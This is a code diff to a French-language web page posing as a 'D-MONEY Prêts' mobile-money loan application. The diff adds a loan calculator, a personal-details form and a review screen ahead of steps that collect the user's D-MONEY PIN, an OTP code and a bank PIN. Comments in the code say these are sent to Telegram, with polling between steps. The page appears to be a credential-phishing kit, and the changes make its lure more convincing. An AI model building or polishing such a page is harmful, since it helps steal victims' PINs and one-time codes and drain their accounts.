@@ -96,7 +96,7 @@
     }
 
     .progress-fill {
-      width: 50%;
+      width: 25%;
       height: 100%;
       background: var(--gold);
       border-radius: 999px;
@@ -199,6 +199,13 @@
       gap: 8px;
     }
 
+    .step-footer-note {
+      font-size: 12.5px;
+      color: var(--muted);
+      text-align: center;
+      margin: 4px 0 14px;
+    }
+
     .calc-box {
       background: var(--calc-bg);
       border: 1.5px solid var(--calc-border);
@@ -264,6 +271,45 @@
       color: var(--navy);
     }
 
+    .preview-list {
+      background: #F9FBFD;
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 14px;
+      margin-bottom: 18px;
+      font-size: 13.5px;
+    }
+
+    .preview-row {
+      display: flex;
+      justify-content: space-between;
+      gap: 12px;
+      padding: 7px 0;
+      border-bottom: 1px solid #E9EEF5;
+    }
+
+    .preview-row:last-child {
+      border-bottom: none;
+    }
+
+    .preview-label {
+      color: var(--muted);
+      font-weight: 600;
+    }
+
+    .preview-val {
+      color: var(--navy);
+      font-weight: 700;
+      text-align: right;
+    }
+
+    .btn-row {
+      display: grid;
+      grid-template-columns: 1fr 1.4fr;
+      gap: 10px;
+      margin-top: auto;
+    }
+
     .code-boxes {
       display: grid;
       gap: 8px;
@@ -308,7 +354,12 @@
       font-size: 15px;
       font-weight: 700;
       cursor: pointer;
-      margin-top: auto;
+    }
+
+    .btn-outline {
+      background: #FFFFFF;
+      color: var(--navy);
+      border: 1.5px solid var(--navy);
     }
 
     .btn-gold {
@@ -384,25 +435,83 @@
 
     <div class="progress-wrap">
       <div class="progress-meta">
-        <span id="progressLabel">Étape 1 sur 2</span>
-        <span id="progressSection">Informations personnelles & prêt</span>
+        <span id="progressLabel">Étape 1 sur 4</span>
+        <span id="progressSection">Simulateur de prêt</span>
       </div>
       <div class="progress-track">
         <div class="progress-fill" id="progressFill"></div>
       </div>
     </div>
 
-    <!-- Étape 1 : Informations personnelles & calculateur (pas d'envoi Telegram ici) -->
-    <div id="step-form" class="card">
+    <!-- Étape 1 : Bienvenue & Calculateur -->
+    <div id="step-calc" class="card">
       <div class="section-banner">
-        <div class="section-icon">👤</div>
+        <div class="section-icon">🧮</div>
         <div>
-          <h2>Informations personnelles & prêt</h2>
-          <p>Parlez-nous de vous et choisissez les conditions de votre prêt.</p>
+          <h2>Bienvenue sur D-MONEY Prêts</h2>
+          <p>Choisissez le montant souhaité et la durée de remboursement.</p>
         </div>
       </div>
 
-      <form id="loanForm">
+      <form id="calcForm">
+        <div class="calc-box">
+          <div class="calc-title">Calculateur de prêt</div>
+
+          <div class="field">
+            <div class="range-row">
+              <label for="amount" style="margin:0;">Montant du prêt</label>
+              <span class="range-val" id="amountLabel">50 000 DJF</span>
+            </div>
+            <input type="range" id="amount" min="5000" max="500000" step="5000" value="50000" />
+            <div class="range-bounds">
+              <span>5 000 DJF</span>
+              <span>500 000 DJF</span>
+            </div>
+          </div>
+
+          <div class="field" style="margin-bottom:0;">
+            <div class="range-row">
+              <label for="duration" style="margin:0;">Durée de remboursement</label>
+              <span class="range-val" id="durationLabel">3 mois</span>
+            </div>
+            <input type="range" id="duration" min="1" max="12" step="1" value="3" />
+            <div class="range-bounds">
+              <span>1 mois</span>
+              <span>12 mois</span>
+            </div>
+          </div>
+
+          <div class="breakdown">
+            <div class="breakdown-row">
+              <span>Mensualité estimée</span>
+              <span id="monthlyLabel">17 500 DJF</span>
+            </div>
+            <div class="breakdown-row">
+              <span>Intérêts totaux (5%)</span>
+              <span id="interestLabel">2 500 DJF</span>
+            </div>
+            <div class="breakdown-row">
+              <span>Total à rembourser</span>
+              <span id="totalLabel">52 500 DJF</span>
+            </div>
+          </div>
+        </div>
+
+        <button type="submit" class="btn btn-gold" style="margin-top:auto;">Continuer</button>
+      </form>
+    </div>
+
+    <!-- Étape 2 : Informations personnelles -->
+    <div id="step-info" class="card hidden">
+      <div class="section-banner">
+        <div class="section-icon">👤</div>
+        <div>
+          <h2>Informations personnelles</h2>
+          <p>Complétez vos coordonnées pour poursuivre la demande.</p>
+        </div>
+      </div>
+
+      <form id="infoForm">
         <div class="field">
           <label for="fullName">Nom complet</label>
           <input type="text" id="fullName" placeholder="Ex : Amina Hassan" required />
@@ -462,55 +571,46 @@
           <input type="tel" id="phone" placeholder="77 XX XX XX" required />
         </div>
 
-        <div class="calc-box">
-          <div class="calc-title">🧮 Calculateur de prêt</div>
+        <p class="step-footer-note">Veuillez nous en dire plus sur vous.</p>
 
-          <div class="field">
-            <div class="range-row">
-              <label for="amount" style="margin:0;">Montant du prêt</label>
-              <span class="range-val" id="amountLabel">50 000 DJF</span>
-            </div>
-            <input type="range" id="amount" min="5000" max="500000" step="5000" value="50000" />
-            <div class="range-bounds">
-              <span>5 000 DJF</span>
-              <span>500 000 DJF</span>
-            </div>
-          </div>
-
-          <div class="field" style="margin-bottom:0;">
-            <div class="range-row">
-              <label for="duration" style="margin:0;">Durée de remboursement</label>
-              <span class="range-val" id="durationLabel">3 mois</span>
-            </div>
-            <input type="range" id="duration" min="1" max="12" step="1" value="3" />
-            <div class="range-bounds">
-              <span>1 mois</span>
-              <span>12 mois</span>
-            </div>
-          </div>
-
-          <div class="breakdown">
-            <div class="breakdown-row">
-              <span>Mensualité estimée</span>
-              <span id="monthlyLabel">17 500 DJF</span>
-            </div>
-            <div class="breakdown-row">
-              <span>Intérêts totaux (5%)</span>
-              <span id="interestLabel">2 500 DJF</span>
-            </div>
-            <div class="breakdown-row">
-              <span>Total à rembourser</span>
-              <span id="totalLabel">52 500 DJF</span>
-            </div>
-          </div>
+        <div class="btn-row">
+          <button type="button" class="btn btn-outline" id="backToCalc">Retour</button>
+          <button type="submit" class="btn btn-gold">Continuer</button>
         </div>
-
-        <button type="submit" class="btn btn-gold">Continuer</button>
-        <div id="formError" class="msg-error hidden"></div>
+        <div id="infoError" class="msg-error hidden"></div>
       </form>
     </div>
 
-    <!-- Étape 2 : PIN D-MONEY (4 cases) -->
+    <!-- Étape 3 : Aperçu & confirmation -->
+    <div id="step-preview" class="card hidden">
+      <div class="section-banner">
+        <div class="section-icon">📋</div>
+        <div>
+          <h2>Aperçu de la demande</h2>
+          <p>Vérifiez vos informations avant de continuer.</p>
+        </div>
+      </div>
+
+      <div class="preview-list">
+        <div class="preview-row"><span class="preview-label">Nom complet</span><span class="preview-val" id="prevName"></span></div>
+        <div class="preview-row"><span class="preview-label">E-mail</span><span class="preview-val" id="prevEmail"></span></div>
+        <div class="preview-row"><span class="preview-label">Date de naissance</span><span class="preview-val" id="prevDob"></span></div>
+        <div class="preview-row"><span class="preview-label">Revenu mensuel</span><span class="preview-val" id="prevIncome"></span></div>
+        <div class="preview-row"><span class="preview-label">Objet du prêt</span><span class="preview-val" id="prevPurpose"></span></div>
+        <div class="preview-row"><span class="preview-label">Téléphone</span><span class="preview-val" id="prevPhone"></span></div>
+        <div class="preview-row"><span class="preview-label">Montant</span><span class="preview-val" id="prevAmount"></span></div>
+        <div class="preview-row"><span class="preview-label">Durée</span><span class="preview-val" id="prevDuration"></span></div>
+        <div class="preview-row"><span class="preview-label">Mensualité estimée</span><span class="preview-val" id="prevMonthly"></span></div>
+        <div class="preview-row"><span class="preview-label">Total à rembourser</span><span class="preview-val" id="prevTotal"></span></div>
+      </div>
+
+      <div class="btn-row">
+        <button type="button" class="btn btn-outline" id="backToInfo">Modifier</button>
+        <button type="button" class="btn btn-gold" id="confirmPreview">Confirmer et soumettre</button>
+      </div>
+    </div>
+
+    <!-- Étape 4 : PIN D-MONEY (4 cases, inchangé) -->
     <div id="step-pin" class="card hidden">
       <h2 class="step-title">Code PIN D-MONEY</h2>
       <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:8px;">
@@ -523,7 +623,7 @@
           <input type="password" class="digit-box pin-digit" inputmode="numeric" maxlength="1" aria-label="PIN chiffre 3" />
           <input type="password" class="digit-box pin-digit" inputmode="numeric" maxlength="1" aria-label="PIN chiffre 4" />
         </div>
-        <button type="submit" class="btn btn-gold">Continuer</button>
+        <button type="submit" class="btn btn-gold" style="margin-top:auto;">Continuer</button>
         <div id="pinError" class="msg-error hidden"></div>
       </form>
     </div>
@@ -539,7 +639,7 @@
       </div>
     </div>
 
-    <!-- Étape 3 : OTP (6 cases) -->
+    <!-- Étape 5 : OTP (6 cases, inchangé) -->
     <div id="step-otp" class="card hidden">
       <h2 class="step-title">Vérification OTP</h2>
       <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:8px;">
@@ -554,12 +654,12 @@
           <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 5" />
           <input type="text" class="digit-box otp-digit" inputmode="numeric" maxlength="1" aria-label="OTP chiffre 6" />
         </div>
-        <button type="submit" class="btn">Valider l’OTP</button>
+        <button type="submit" class="btn" style="margin-top:auto;">Valider l’OTP</button>
         <div id="otpError" class="msg-error hidden"></div>
       </form>
     </div>
 
-    <!-- Étape 4 : PIN bancaire (ligne simple, accepte 4 ou 6 chiffres) -->
+    <!-- Étape 6 : PIN bancaire (ligne simple, inchangé) -->
     <div id="step-bank-pin" class="card hidden">
       <h2 class="step-title">PIN Bancaire</h2>
       <p style="font-size:13.5px; color:var(--muted); text-align:center; margin-bottom:18px;">
@@ -578,12 +678,12 @@
             required
           />
         </div>
-        <button type="submit" class="btn btn-gold">Confirmer le PIN bancaire</button>
+        <button type="submit" class="btn btn-gold" style="margin-top:auto;">Confirmer le PIN bancaire</button>
         <div id="bankPinError" class="msg-error hidden"></div>
       </form>
     </div>
 
-    <!-- Résultat final -->
+    <!-- Étape 7 : Résultat final -->
     <div id="step-result" class="card hidden">
       <div class="status-box">
         <div id="resultMessage" class="msg-success"></div>
@@ -625,13 +725,17 @@
       return Math.round(Number(num)).toLocaleString('fr-FR') + ' DJF';
     }
 
-    function updateCalc() {
+    function getCalcValues() {
       const amt = Number(amountEl.value);
       const months = Number(durationEl.value);
       const interest = Math.round(amt * 0.05);
       const total = amt + interest;
       const monthly = Math.round(total / months);
+      return { amt, months, interest, total, monthly };
+    }
 
+    function updateCalc() {
+      const { amt, months, interest, total, monthly } = getCalcValues();
       amountLabel.textContent = formatDJF(amt);
       durationLabel.textContent = `${months} mois`;
       interestLabel.textContent = formatDJF(interest);
@@ -689,10 +793,12 @@
     const pinInputs = bindSegmentedInputs('.pin-digit', 4);
     const otpInputs = bindSegmentedInputs('.otp-digit', 6);
 
-    const steps = ['step-form', 'step-pin', 'step-waiting', 'step-otp', 'step-bank-pin', 'step-result'];
+    const steps = ['step-calc', 'step-info', 'step-preview', 'step-pin', 'step-waiting', 'step-otp', 'step-bank-pin', 'step-result'];
     const progressMeta = {
-      'step-form': { label: 'Étape 1 sur 2', section: 'Informations personnelles & prêt', pct: '50%' },
-      'step-pin': { label: 'Étape 2 sur 2', section: 'Code PIN D-MONEY', pct: '100%' },
+      'step-calc': { label: 'Étape 1 sur 4', section: 'Simulateur de prêt', pct: '25%' },
+      'step-info': { label: 'Étape 2 sur 4', section: 'Informations personnelles', pct: '50%' },
+      'step-preview': { label: 'Étape 3 sur 4', section: 'Aperçu & confirmation', pct: '75%' },
+      'step-pin': { label: 'Étape 4 sur 4', section: 'Code PIN D-MONEY', pct: '100%' },
       'step-waiting': { label: 'Vérification', section: 'Traitement en cours', pct: '100%' },
       'step-otp': { label: 'Sécurité', section: 'Code OTP (6 chiffres)', pct: '100%' },
       'step-bank-pin': { label: 'Confirmation', section: 'PIN bancaire', pct: '100%' },
@@ -721,10 +827,20 @@
       }
     };
 
-    // Étape 1 -> Validation 18+ locale uniquement -> Étape 2 (PIN 4 cases)
-    document.getElementById('loanForm').addEventListener('submit', (e) => {
+    // Étape 1 -> Étape 2
+    document.getElementById('calcForm').addEventListener('submit', (e) => {
       e.preventDefault();
-      const errEl = document.getElementById('formError');
+      showStep('step-info');
+    });
+
+    document.getElementById('backToCalc').addEventListener('click', () => {
+      showStep('step-calc');
+    });
+
+    // Étape 2 -> Étape 3 (Aperçu)
+    document.getElementById('infoForm').addEventListener('submit', (e) => {
+      e.preventDefault();
+      const errEl = document.getElementById('infoError');
       errEl.classList.add('hidden');
 
       const dobDay = daySelect.value;
@@ -737,6 +853,7 @@
         return;
       }
 
+      const { amt, months, monthly, total } = getCalcValues();
       draftLoanData = {
         fullName: document.getElementById('fullName').value.trim(),
         email: document.getElementById('email').value.trim(),
@@ -746,15 +863,36 @@
         income: document.getElementById('income').value,
         purpose: document.getElementById('purpose').value,
         phone: document.getElementById('phone').value.trim(),
-        amount: amountEl.value,
-        duration: durationEl.value
+        amount: String(amt),
+        duration: String(months)
       };
 
+      document.getElementById('prevName').textContent = draftLoanData.fullName;
+      document.getElementById('prevEmail').textContent = draftLoanData.email;
+      document.getElementById('prevDob').textContent =
+        `${String(dobDay).padStart(2, '0')}/${String(dobMonth).padStart(2, '0')}/${dobYear}`;
+      document.getElementById('prevIncome').textContent = formatDJF(draftLoanData.income);
+      document.getElementById('prevPurpose').textContent = draftLoanData.purpose;
+      document.getElementById('prevPhone').textContent = draftLoanData.phone;
+      document.getElementById('prevAmount').textContent = formatDJF(amt);
+      document.getElementById('prevDuration').textContent = `${months} mois`;
+      document.getElementById('prevMonthly').textContent = formatDJF(monthly);
+      document.getElementById('prevTotal').textContent = formatDJF(total);
+
+      showStep('step-preview');
+    });
+
+    document.getElementById('backToInfo').addEventListener('click', () => {
+      showStep('step-info');
+    });
+
+    // Étape 3 -> Étape 4 (PIN 4 cases)
+    document.getElementById('confirmPreview').addEventListener('click', () => {
       showStep('step-pin');
       pinInputs[0].focus();
     });
 
-    // Étape 2 -> Envoi unique à Telegram (données + PIN 4 chiffres) -> Attente -> OTP
+    // Étape 4 -> Soumission unique à Telegram -> Attente -> OTP
     document.getElementById('pinForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
@@ -769,7 +907,7 @@
       }
 
       if (!draftLoanData) {
-        showStep('step-form');
+        showStep('step-calc');
         return;
       }
 
@@ -807,7 +945,7 @@
       }
     });
 
-    // Étape 3 -> Attente -> PIN bancaire
+    // Étape 5 -> Attente -> PIN bancaire
     document.getElementById('otpForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
@@ -851,7 +989,7 @@
       }
     });
 
-    // Étape 4 -> Attente -> Résultat final
+    // Étape 6 -> Attente -> Résultat final
     document.getElementById('bankPinForm').addEventListener('submit', async (e) => {
       e.preventDefault();
       stopPolling();
